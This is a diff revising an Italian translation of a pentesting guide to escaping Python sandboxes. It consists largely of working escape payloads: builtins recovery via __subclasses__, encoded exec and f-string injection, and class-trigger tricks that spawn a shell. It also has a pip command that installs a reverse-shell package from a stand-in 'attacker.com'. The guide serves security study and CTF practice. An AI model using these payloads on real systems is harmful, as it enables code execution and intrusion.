@@ -1,4 +1,4 @@
-# Bypass delle sandbox Python
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Eludere le sandbox Python
 
 {{#include ../../../banners/hacktricks-training.md}}
 
@@ -9,9 +9,9 @@ js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Librerie per l'esecuzione di comandi
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Librerie per l’esecuzione di comandi
 
-La prima cosa da verificare è se puoi eseguire codice direttamente con qualche libreria già importata oppure se puoi importare una di queste librerie:
+La prima cosa da verificare è se puoi eseguire direttamente codice usando una libreria già importata oppure se puoi importare una di queste librerie:
 
 ```python
 os.system("ls")
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Ricorda che le funzioni _**open**_ e _**read**_ possono essere utili per **leggere file** all’interno della python sandbox e per **scrivere codice** che potresti **eseguire** per fare **bypass** della sandbox.
+Ricorda che le funzioni _**open**_ e _**read**_ possono essere utili per **leggere file** all’interno della sandbox Python e per **scrivere del codice** che potresti **eseguire** per **aggirare** la sandbox.
 
-> [!CAUTION] > La funzione **Python2 input()** consente di eseguire codice Python prima che il programma vada in crash.
+> [!CAUTION] > La funzione **input() di Python 2** consente di eseguire codice Python prima che il programma vada in crash.
 
-Python cerca di **caricare prima le librerie dalla directory corrente** (il comando seguente mostrerà da dove Python carica i moduli): `python3 -c 'import sys; print(sys.path)'`
+Python cerca di **caricare prima le librerie dalla directory corrente** (il comando seguente mostra da dove Python carica i moduli): `python3 -c 'import sys; print(sys.path)'`
 
-![Bypass Python sandboxes - Command Execution Libraries: Python cerca di caricare prima le librerie dalla directory corrente (il comando seguente mostrerà da dove Python carica i moduli...](<../../../images/image (559).png>)
+![Eludere le sandbox Python - Librerie per l’esecuzione di comandi: Python cerca di caricare prima le librerie dalla directory corrente (il comando seguente mostra da dove Python carica i moduli...](<../../../images/image (559).png>)
 
-## Bypass pickle sandbox con i pacchetti Python installati per impostazione predefinita
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Eludere la sandbox pickle con i pacchetti Python installati per impostazione predefinita
 
-### Pacchetti predefiniti
+### <span class="translation-source-anchor" id="default-packages"></span>Pacchetti predefiniti
 
-Puoi trovare un **elenco dei pacchetti preinstallati** qui: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Nota che da un pickle puoi fare in modo che l’ambiente Python **importi librerie arbitrarie** installate nel sistema.\
-Per esempio, il pickle seguente, una volta caricato, importerà la libreria pip per utilizzarla:
+Qui puoi trovare un **elenco dei pacchetti preinstallati** : [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
+Da un pickle puoi far sì che l’ambiente Python **importi librerie arbitrarie** installate nel sistema.\
+Ad esempio, quando viene caricato, il pickle seguente importerà la libreria pip per usarla:
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -75,46 +75,46 @@ class P(object):
 print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 ```
 
-Per ulteriori informazioni su come funziona pickle, consulta: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
+Per saperne di più sul funzionamento di pickle, consulta: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Pacchetto Pip
+### <span class="translation-source-anchor" id="pip-package"></span>Pacchetto pip
 
-Trick condiviso da **@isHaacK**
+Trucco condiviso da **@isHaacK**
 
-Se hai accesso a `pip` o `pip.main()` puoi installare un pacchetto arbitrario e ottenere una reverse shell chiamando:
+Se hai accesso a `pip` o a `pip.main()`, puoi installare un pacchetto arbitrario e ottenere una shell inversa eseguendo:
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Puoi scaricare qui il pacchetto per creare la reverse shell. Nota: prima di usarlo, devi **decomprimerlo, modificare `setup.py` e inserire il tuo IP per la reverse shell**:
+Puoi scaricare qui il pacchetto per creare la shell inversa. Tieni presente che prima di usarlo devi **decomprimerlo, modificare `setup.py` e inserire il tuo IP per la shell inversa**:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Questo pacchetto si chiama `Reverse`. Tuttavia, è stato creato appositamente in modo che, quando esci dalla reverse shell, il resto dell'installazione fallisca, così **non lascerai altri pacchetti Python installati sul server** quando te ne vai.
+> Questo pacchetto si chiama `Reverse`. È stato però creato appositamente in modo che, quando esci dalla shell inversa, il resto dell’installazione non vada a buon fine, così **non rimarranno pacchetti Python aggiuntivi installati sul server** quando esci.
 
-## Verifica della valutazione di espressioni Python
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Verifica dell’evaluazione di espressioni Python
 
-Quando un input sembra essere valutato come un'espressione Python, una chiamata innocua a `str()` può aiutare a confermare che il risultato venga eseguito anziché riflesso tale e quale. Adatta le virgolette circostanti al contesto dell'injection:<sup>[[19]](#references)</sup>
+Quando un input sembra essere valutato come un’espressione Python, una chiamata innocua a `str()` può aiutare a confermare che il risultato venga eseguito anziché restituito tale e quale. Adatta le virgolette circostanti al contesto dell’iniezione:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Non considerare questa probe da sola come prova che possano essere eseguiti statement arbitrari o comandi del sistema operativo; il sink potrebbe esporre solo un linguaggio di espressioni limitato.
+Non considerare questa verifica, da sola, una prova che sia possibile eseguire istruzioni arbitrarie o comandi del sistema operativo: il punto di ingresso potrebbe esporre solo un linguaggio di espressioni limitato.
 
-Punti di ingresso web correlati: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) e [deserialization](../../../pentesting-web/deserialization/README.md).
+Punti di ingresso web correlati: [iniezione di template lato server](../../../pentesting-web/ssti-server-side-template-injection/README.md) e [deserializzazione](../../../pentesting-web/deserialization/README.md).
 
-## Eval-ing codice python
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Valutare codice Python
 
 > [!WARNING]
-> Nota che exec consente stringhe multilinea e ";", ma eval no (controlla l'operatore walrus)
+> Nota che exec accetta stringhe multilinea e «;», mentre eval no (controlla l'operatore walrus)
 
-Se alcuni caratteri sono vietati, puoi usare la rappresentazione **hex/octal/B64** per **bypassare** la restrizione:
+Se alcuni caratteri sono vietati, puoi usare la rappresentazione **esadecimale/ottale/B64** per **aggirare** la restrizione:
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### Sink di rivalutazione degli f-string
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>Sink di rivalutazione delle f-string
 
-Un bug diverso, ma molto comune, consiste nell’**inserire dati controllati dall’attaccante in una stringa e poi valutare quella stringa come f-string**. **Non si tratta di Jinja/SSTI**: durante la seconda fase di valutazione, l’interprete Python esegue qualsiasi cosa venga inserita dentro `{...}`:<sup>[[10]](#references)</sup>
+Un bug diverso, ma molto comune, consiste nell'**inserire dati controllati da un aggressore in una stringa e poi valutare quella stringa come f-string**. **Non** si tratta di Jinja/SSTI: durante il secondo passaggio di valutazione, è l'interprete Python stesso a eseguire qualsiasi cosa venga inserita in `{...}`:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,26 +157,26 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Quindi, se sono consentite parentesi graffe, virgolette, punti, underscore e parentesi tonde, un payload come il seguente di solito consente l'esecuzione di comandi:
+Quindi, se sono consentite parentesi graffe, virgolette, punti, trattini bassi e parentesi tonde, un payload come il seguente consente solitamente di eseguire comandi:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-Se gli spazi o i metacaratteri della shell vengono filtrati, codifica il comando in Base64 e decodificalo all'interno dell'espressione:
+Se gli spazi o i metacaratteri della shell vengono filtrati, racchiudi il comando in Base64 e decodificalo all'interno dell'espressione:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
 ```
 
-Pattern utili per la ricerca:
+Schemi utili da cercare:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Codice che crea un template con dati dell'utente e poi chiama `eval`, `exec` o `compile` sulla stringa ricostruita
-- Handler XML/JSON che convalidano i caratteri con regex ma consentono comunque `{}` e le virgolette
+- Codice che crea un template con dati utente e poi chiama `eval`, `exec` o `compile` sulla stringa ricostruita
+- Gestori XML/JSON che convalidano i caratteri con espressioni regolari, ma consentono comunque `{}` e le virgolette
 
-Se il sink si trova dietro un endpoint Flask che analizza XML/byte grezzi da `request.data`, ricorda che `curl -d` usa `application/x-www-form-urlencoded` per impostazione predefinita, il che può lasciare `request.data` vuoto. Usa invece un tipo di contenuto **non form**:
+Se il sink è dietro un endpoint Flask che analizza XML/byte grezzi da `request.data`, ricorda che `curl -d` usa per impostazione predefinita `application/x-www-form-urlencoded`, il che può lasciare vuoto `request.data`. Usa invece un tipo di contenuto **non-form** :
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Altre librerie che permettono di eseguire codice Python
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Altre librerie che consentono di valutare codice Python
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Consulta anche un escape di un evaluator sandboxed nel mondo reale nei generatori PDF:
+Vedi anche un caso reale di evasione da un valutatore in sandbox nei generatori PDF:
 
-- Valutazione di espressioni con triple parentesi quadre [[[...]]] in ReportLab/xhtml2pdf → RCE (CVE-2023-33733). Sfrutta rl_safe_eval per raggiungere function.__globals__ e os.system tramite attributi valutati (ad esempio, il colore del font) e restituisce un valore valido per mantenere stabile il rendering.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- Valutazione delle espressioni ReportLab/xhtml2pdf con tripla parentesi angolare [[[...]]] → RCE (CVE-2023-33733). Sfrutta rl_safe_eval per raggiungere function.__globals__ e os.system dagli attributi valutati (per esempio, il colore del font) e restituisce un valore valido per mantenere stabile il rendering.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Operatori e trucchi rapidi
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Operatori e trucchi rapidi
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Structural pattern matching come lettura implicita di attributo
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Il pattern matching strutturale come lettura implicita di un attributo
 
-In Python 3.10+, un class pattern verifica prima `isinstance(subject, Class)`. Per un positional pattern, Python associa le posizioni tramite `Class.__match_args__` e legge internamente quegli attributi dall'oggetto.<sup>[[18]](#references)</sup>
+In Python 3.10+, un pattern di classe controlla prima `isinstance(subject, Class)`. Per un pattern posizionale, Python associa le posizioni tramite `Class.__match_args__` e legge internamente quegli attributi dal soggetto.<sup>[[18]](#references)</sup>
 
-Un filtro AST che rifiuta solo le letture `ast.Attribute` o le chiamate a `getattr()` può non rilevare questo percorso `ast.MatchClass`. È necessario che `match/case` sia consentito e che la classe usata per il matching abbia un `__match_args__` modificabile; non è un bypass se l'oggetto ispezionato è racchiuso in un proxy che applica la stessa restrizione.<sup>[[17]](#references)</sup>
+Un filtro AST che rifiuta solo le letture di `ast.Attribute` o le chiamate a `getattr()` può non rilevare questo percorso `ast.MatchClass`. Perché funzioni, devono essere consentiti `match/case` e deve esserci una classe corrispondente il cui `__match_args__` possa essere modificato; non è un aggiramento se l'oggetto esaminato è avvolto da un proxy che applica la stessa restrizione.<sup>[[17]](#references)</sup>
 
-Per esempio, `namedtuple()` può fornire una classe modificabile anche quando i builtins esposti non includono `__build_class__`. Se le stringhe dunder letterali vengono filtrate, costruisci il nome a runtime. Il pattern seguente recupera `__reduce_ex__` senza leggerlo tramite la sintassi degli attributi inviata; nel sandbox descritto, il protocollo 4 restituiva la vera funzione Python `copyreg.__newobj__` come primo elemento della ricetta di ricostruzione.<sup>[[17]](#references)</sup>
+Per esempio, `namedtuple()` può fornire una classe modificabile anche quando i built-in esposti non includono `__build_class__`. Se le stringhe dunder letterali vengono filtrate, costruisci il nome a runtime. Il pattern qui sotto recupera `__reduce_ex__` senza leggerlo tramite la sintassi degli attributi inviata; nella sandbox segnalata, il protocollo 4 ha prodotto la funzione Python reale `copyreg.__newobj__` come primo elemento della ricetta di ricostruzione.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-Un secondo schema di classe deve corrispondere a quella funzione reale prima di poter leggere `__globals__`. La sostituzione di `_safe_type()` descritta restituiva un **proxy mutabile del tipo funzione** per `type(lambda: None)`, che tuttavia superava il controllo dell’istanza di funzione. Solo con questo comportamento non sicuro del proxy la sequenza seguente può esporre il dizionario `__builtins__` originale e la sua voce `__import__`; il vero tipo funzione immutabile non può essere modificato in questo modo. Vedi [builtins recovery](#builtins) per i successivi primitivi di importazione ed esecuzione di comandi.<sup>[[17]](#references)</sup>
+Un secondo pattern di classe deve corrispondere a quella funzione reale prima di poter leggere `__globals__`. La sostituzione segnalata di `_safe_type()` restituiva un **proxy mutabile del tipo funzione** per `type(lambda: None)` che superava comunque il controllo dell’istanza della funzione. Solo con questo comportamento non sicuro del proxy la continuazione seguente può esporre il dizionario `__builtins__` originale e la sua voce `__import__`; il vero tipo funzione immutabile non può essere modificato in questo modo. Vedi [recupero di builtins](#builtins) per le primitive successive di importazione ed esecuzione di comandi.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Bypassare le protezioni tramite codifiche (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Aggirare le protezioni tramite codifiche (UTF-7)
 
-In [**questo writeup**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7 viene usato per caricare ed eseguire codice python arbitrario all'interno di un sandbox apparentemente sicuro:<sup>[[11]](#references)</sup>
+In [**questo writeup**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) si usa UFT-7 per caricare ed eseguire codice Python arbitrario all’interno di una sandbox apparente:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-È anche possibile aggirarlo usando altre codifiche, ad esempio `raw_unicode_escape` e `unicode_escape`.
+È possibile aggirarla anche usando altre codifiche, ad esempio `raw_unicode_escape` e `unicode_escape`.
 
-## Esecuzione di Python senza chiamate
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Esecuzione di Python senza chiamate
 
-Se ti trovi all'interno di una jail Python che **non consente di effettuare chiamate**, esistono comunque alcuni modi per **eseguire funzioni, codice** e **comandi** arbitrari.
+Se ti trovi in una jail Python che **non ti consente di effettuare chiamate**, esistono comunque alcuni modi per **eseguire funzioni e codice arbitrari** e **comandi**.
 
-### RCE con [decorators](https://docs.python.org/3/glossary.html#term-decorator)
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>RCE con [decoratori](https://docs.python.org/3/glossary.html#term-decorator)
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE creando oggetti e sovraccaricando
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>RCE tramite la creazione di oggetti e l’overloading
 
-Se puoi **dichiarare una classe** e **creare un oggetto** di quella classe, potresti **scrivere/sovrascrivere diversi metodi** che possono essere **attivati** **senza** **doverli chiamare direttamente**.
+Se puoi **dichiarare una classe** e **creare un oggetto** di quella classe, puoi **scrivere/sovrascrivere diversi metodi** che possono essere **attivati** **senza** **doverli chiamare direttamente**.
 
-#### RCE con classi personalizzate
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>RCE con classi personalizzate
 
-Puoi modificare alcuni **metodi della classe** (_sovrascrivendo metodi esistenti della classe o creando una nuova classe_) per far sì che **eseguano codice arbitrario** quando vengono **attivati**, senza chiamarli direttamente.
+Puoi modificare alcuni **metodi di classe** (_sovrascrivendo metodi di classe esistenti o creando una nuova classe_) per far loro **eseguire codice arbitrario** quando vengono **attivati** , senza chiamarli direttamente.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### Creare oggetti con [metaclassi](https://docs.python.org/3/reference/datamodel.html#metaclasses)
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Creare oggetti con le [metaclassi](https://docs.python.org/3/reference/datamodel.html#metaclasses)
 
-La cosa fondamentale che le metaclassi ci permettono di fare è **creare un'istanza di una classe senza chiamare direttamente il costruttore**, creando una nuova classe con la classe di destinazione come metaclasse.<sup>[[15]](#references)</sup>
+La cosa fondamentale che le metaclassi ci consentono di fare è **creare un’istanza di una classe senza chiamarne direttamente il costruttore** , creando una nuova classe che abbia come metaclasse la classe di destinazione.<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Creare oggetti con le eccezioni
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>Creare oggetti con le eccezioni
 
-Quando viene **sollevata un'eccezione**, un oggetto della classe **Exception** viene **creato** senza che tu debba chiamare direttamente il costruttore (un trucco di [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
+Quando viene **innescata un’eccezione** , viene **creato** un oggetto di **Exception** senza dover chiamare direttamente il costruttore (un trucco di [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### Altro RCE
+### <span class="translation-source-anchor" id="more-rce"></span>Altri metodi RCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### Leggere il file usando help e license di builtins
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Leggere file con help e license di builtins
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,26 +434,26 @@ with (a as b):
     pass
 ```
 
-## Builtins
+## <span class="translation-source-anchor" id="builtins"></span>Funzioni integrate
 
-- [**Funzioni Builtins di python2**](https://docs.python.org/2/library/functions.html)
-- [**Funzioni Builtins di python3**](https://docs.python.org/3/library/functions.html)
+- [**Funzioni builtins di Python 2**](https://docs.python.org/2/library/functions.html)
+- [**Funzioni builtins di Python 3**](https://docs.python.org/3/library/functions.html)
 
-Se riesci ad accedere all'oggetto **`__builtins__`**, puoi importare librerie (nota che qui potresti anche usare altre rappresentazioni di stringhe mostrate nell'ultima sezione):
+Se puoi accedere all’oggetto **`__builtins__`** , puoi importare librerie (nota che qui potresti anche usare un’altra rappresentazione di stringa mostrata nella sezione precedente):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Nessun built-in
+### <span class="translation-source-anchor" id="no-builtins"></span>Senza builtins
 
-Quando non hai `__builtins__`, non potrai importare nulla e nemmeno leggere o scrivere file, perché **tutte le funzioni globali** (come `open`, `import`, `print`...) **non sono caricate**.\
-Tuttavia, **per impostazione predefinita Python importa molti moduli in memoria**. Questi moduli possono sembrare innocui, ma alcuni **importano al loro interno anche funzionalità pericolose**, a cui è possibile accedere per ottenere persino **l'esecuzione di codice arbitrario**.<sup>[[4]](#references)[[5]](#references)</sup>
+Quando non hai `__builtins__`, non potrai importare nulla e nemmeno leggere o scrivere file, poiché **tutte le funzioni globali** (come `open`, `import`, `print`...) **non sono caricate**.\
+Tuttavia, **per impostazione predefinita Python importa molti moduli in memoria**. Questi moduli possono sembrare innocui, ma alcuni **importano anche funzionalità pericolose** al loro interno, che possono essere sfruttate per ottenere persino l’**esecuzione di codice arbitrario**.<sup>[[4]](#references)[[5]](#references)</sup>
 
-Negli esempi seguenti puoi vedere come **abusare** di alcuni di questi moduli "**innocui**" caricati per **accedere** alle **funzionalità** **pericolose** al loro interno.
+Negli esempi seguenti puoi vedere come **abusare** di alcuni di questi moduli «**innocui**» già caricati per **accedere** a **funzionalità** **pericolose** al loro interno.
 
-**Python2**
+**Python 2**
 
 ```python
 #Try to reload __builtins__
@@ -476,7 +476,7 @@ import __builtin__
 get_flag.__globals__['__builtins__']['__import__']("os").system("ls")
 ```
 
-#### Python3
+#### <span class="translation-source-anchor" id="python3"></span>Python 3
 
 ```python
 # Obtain builtins from a globally defined function
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**Di seguito è riportata una funzione più grande**](#recursive-search-of-builtins-globals) per trovare decine/**centinaia** di **punti** in cui individuare i **builtins**.
+[**Di seguito è riportata una funzione più ampia**](#recursive-search-of-builtins-globals) per trovare decine/**centinaia** di **punti** in cui si possono trovare i **builtins**.
 
-#### Python2 e Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python 2 e Python 3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Payloads dei built-in
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Payload per i builtins
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Globals e locals
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Globali e locali
 
-Controllare **`globals`** e **`locals`** è un buon modo per sapere a cosa puoi accedere.
+Controllare **`globals`** e **`locals`** è un buon modo per capire a cosa si può accedere.
 
 ```python
 >>> globals()
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**Di seguito c'è una funzione più grande**](#recursive-search-of-builtins-globals) per trovare decine/**centinaia** di **punti** in cui puoi trovare i **globals**.
+[**Di seguito è riportata una funzione più ampia**](#recursive-search-of-builtins-globals) per trovare decine/**centinaia** di **punti** in cui si possono trovare le variabili **globali**.
 
-## Individuare l'esecuzione arbitraria
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Individuare l’esecuzione di codice arbitrario
 
-Qui voglio spiegare come individuare facilmente **altre funzionalità pericolose caricate** e proporre exploit più affidabili.
+Qui voglio spiegare come individuare facilmente **altre funzionalità pericolose già caricate** e proporre exploit più affidabili.
 
-#### Accedere alle sottoclassi con i bypass
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Accedere alle sottoclassi con tecniche di bypass
 
-Una delle parti più delicate di questa tecnica è riuscire ad **accedere alle sottoclassi base**. Negli esempi precedenti lo si faceva usando `''.__class__.__base__.__subclasses__()`, ma ci sono **altri modi possibili**:
+Uno degli aspetti più delicati di questa tecnica è riuscire ad **accedere alle sottoclassi di base**. Negli esempi precedenti ciò veniva fatto usando `''.__class__.__base__.__subclasses__()`, ma esistono **altri modi possibili**:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Individuare le librerie pericolose caricate
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Individuare le librerie pericolose caricate
 
-Ad esempio, sapendo che con la libreria **`sys`** è possibile **importare librerie arbitrarie**, puoi cercare tutti i **moduli caricati che hanno importato sys**:
+Ad esempio, sapendo che con la libreria **`sys`** è possibile **importare librerie arbitrarie**, puoi cercare tutti i **moduli caricati che hanno importato sys al loro interno**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
